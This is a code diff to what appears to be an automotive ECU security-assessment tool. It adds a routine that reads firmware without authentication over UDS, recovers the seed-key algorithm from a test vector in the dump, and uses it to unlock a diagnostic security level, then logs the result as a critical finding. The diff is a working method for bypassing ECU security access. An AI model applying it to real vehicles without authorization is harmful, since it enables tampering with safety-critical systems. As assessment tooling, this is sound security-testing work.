@@ -21,7 +21,7 @@ response, and never brute forces a full key space.
 from __future__ import annotations
 
 from ..knowledge import r155_for, constant_seed, low_entropy_seed
-from ..knowledge.seedkey import build_library, derive_transform
+from ..knowledge.seedkey import build_library, derive_transform, FW_SKTV_MARKER, FW_SKTV_ADDR
 from ..protocol.uds import NegativeResponse
 from ..safety.interlocks import SECACCESS
 from ..transport.base import TransportTimeout
@@ -164,12 +164,64 @@ class SecurityAccess(Worker):
             ctx.cover("security_levels", f"0x{level:02X}", "weak")
             return "cracked"
 
-        # Library exhausted. Try a supplied key provider (for example Zero).
+        # Library exhausted. Try to recover the algorithm from firmware, if an
+        # unauthenticated memory read is possible. Two weaknesses chained.
+        if self._try_firmware_recovery(ctx, level):
+            return "firmware"
+        # Then a supplied key provider (for example Zero).
         if self._try_provider(ctx, level):
             return "provider"
 
         ctx.cover("security_levels", f"0x{level:02X}", "sound")
         return "resisted"
+
+    def _try_firmware_recovery(self, ctx: WorkerContext, level: int) -> bool:
+        """Read firmware without auth, recover the seed-key algorithm, unlock.
+
+        Works only when memory is readable unauthenticated, which is itself a
+        weakness. A seed-key pair in the dump reveals the transform, even a
+        custom one with a per-ECU secret the blind library cannot guess.
+"""
+        try:
+            region = ctx.uds.read_memory_by_address(FW_SKTV_ADDR, 12)
+        except (NegativeResponse, TransportTimeout):
+            return False
+        if len(region) < 12 or not region.startswith(FW_SKTV_MARKER):
+            return False
+        seed0, key0 = region[4:8], region[8:12]
+        derived = derive_transform(seed0, key0)
+        if not derived:
+            return False
+        scheme, transform = derived
+        live = self._fresh_seed(ctx, level)
+        if not live:
+            return False
+        try:
+            key = transform(live)
+        except Exception:
+            return False
+        ctx.safety.check(SECACCESS)
+        try:
+            resp = ctx.uds.security_access_send_key(level, key)
+        except (NegativeResponse, TransportTimeout):
+            return False
+        ev = ctx.evidence.add(
+            f"security access level 0x{level:02X} unlocked via firmware-recovered '{scheme}'",
+            request=bytes([0x27, level + 1]) + key, response=resp.raw, worker=self.name)
+        ctx.finding(
+            title=f"Security access key recovered from unauthenticated firmware read (level 0x{level:02X})",
+            severity="critical",
+            detail=f"Memory was readable without authentication. A seed-key test vector in the "
+                   f"dump revealed the algorithm '{scheme}', which unlocked level 0x{level:02X}. "
+                   f"Seed {live.hex()} -> key {key.hex()}. Two weaknesses chained: an "
+                   "unauthenticated memory read and recoverable key material.",
+            asset_keys=[f"seclevel:0x{level:02X}"], evidence_ids=[ev.id],
+            r155_class=r155_for(self.name), cwe="CWE-1391")
+        ctx.exploration.add_fact(
+            f"Level 0x{level:02X} unlocked via firmware-recovered algorithm '{scheme}'.",
+            parent=ctx.exploration.goal.id, anchors=[ev.id])
+        ctx.cover("security_levels", f"0x{level:02X}", "weak")
+        return True
 
     def _try_provider(self, ctx: WorkerContext, level: int) -> bool:
         provider = getattr(self, "_provider", None)
